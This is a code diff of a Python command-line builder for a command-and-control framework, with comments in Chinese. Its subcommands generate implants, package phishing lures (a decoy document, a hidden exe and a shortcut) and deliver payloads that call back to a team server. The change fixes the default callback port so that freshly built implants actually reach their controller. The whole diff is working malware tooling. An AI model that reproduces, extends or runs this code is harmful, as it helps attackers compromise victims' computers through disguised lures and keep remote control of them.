@@ -211,10 +211,20 @@ def cmd_gen(args):
     host = (args.host or "").strip() or (cfg.get("default_payload_host") or "").strip()
     if not host:
         raise SystemExit("[!] 没给 --host，配置里也没有 default_payload_host")
+    # 端口同理：不填就取服务器实际监听的 tcp_port。
+    #
+    # 这里原先硬编码 8443，服务器换成 18443 之后没跟着改，结果是
+    # 「不带 --port 构建出来的载荷全部连 8443」—— 一个没人监听的端口。
+    # 现象是载荷双击后进程正常活着、AutoOps 日志一行不缺，就是不上线，
+    # 从进程侧完全看不出问题。控制台和 API 一直传显式端口，所以只有
+    # 命令行构建这一条路中招，藏得很深。
+    port = args.port
+    if not port:
+        port = int(cfg.get("tcp_port") or 8443)
     spec = {
         "name": args.name or ("yj_" + base64.b32encode(os.urandom(4)).decode().lower().rstrip("=")),
         "host": host,
-        "port": args.port,
+        "port": port,
         "transport": args.transport,
         "mode": args.mode,
         "sleep": args.sleep,
@@ -293,10 +303,12 @@ def cmd_bait(args):
     host = (args.host or "").strip() or (cfg.get("default_payload_host") or "").strip()
     if not host:
         raise SystemExit("[!] 没给 --host，配置里也没有 default_payload_host")
+    # 不填端口就跟随服务器实际监听的 tcp_port，理由见 cmd_gen
+    port = args.port or int(cfg.get("tcp_port") or 8443)
     spec = {
         "name": name,
         "host": host,
-        "port": args.port,
+        "port": port,
         "transport": args.transport,
         "mode": args.mode,
         "sleep": args.sleep,
@@ -379,7 +391,8 @@ def cmd_deliver(args):
         spec = {
             "name": name,
             "host": args.host,
-            "port": args.port,
+            # 不填端口就跟随服务器实际监听的 tcp_port，理由见 cmd_gen
+            "port": args.port or int(cfg.get("tcp_port") or 8443),
             "transport": args.transport,
             "mode": args.mode,
             "sleep": args.sleep,
@@ -835,7 +848,10 @@ def main(argv=None):
     gp = sub.add_parser("gen", help="生成植入体")
     gp.add_argument("--host", default=None,
                     help="回连域名或 IP，不填用配置里的 default_payload_host")
-    gp.add_argument("--port", type=int, default=8443)
+    gp.add_argument("--port", type=int, default=None,
+                    help="回连端口，不填用配置里的 tcp_port（默认 8443）。"
+                         "服务器换过端口时必须传这个，否则生成的载荷连的是旧端口，"
+                         "双击运行看着正常，永远不上线")
     gp.add_argument("--transport", default="tcp",
                     choices=["tcp", "http", "https", "dns"])
     gp.add_argument("--mode", default="session", choices=["session", "beacon"])
@@ -869,7 +885,8 @@ def main(argv=None):
     bp = sub.add_parser("bait", help="一条命令产出成品投递包（文档伪装 + 隐藏 exe + 快捷方式）")
     bp.add_argument("--host", default=None,
                     help="团队服务器域名或 IP，不填用配置里的 default_payload_host")
-    bp.add_argument("--port", type=int, default=8443)
+    bp.add_argument("--port", type=int, default=None,
+                    help="回连端口，不填用配置里的 tcp_port（默认 8443）")
     bp.add_argument("--transport", default="tcp",
                     choices=["tcp", "http", "https", "dns"])
     bp.add_argument("--mode", default="session", choices=["session", "beacon"])
@@ -896,7 +913,8 @@ def main(argv=None):
                     help="投递形态")
     dp.add_argument("--exe", default=None, help="现成载荷 exe（不给则需 --host 现场编译）")
     dp.add_argument("--host", default=None, help="团队服务器地址（现场编译载荷时必填）")
-    dp.add_argument("--port", type=int, default=8443)
+    dp.add_argument("--port", type=int, default=None,
+                    help="回连端口，不填用配置里的 tcp_port（默认 8443）")
     dp.add_argument("--transport", default="tcp",
                     choices=["tcp", "http", "https", "dns"])
     dp.add_argument("--mode", default="beacon", choices=["session", "beacon"])
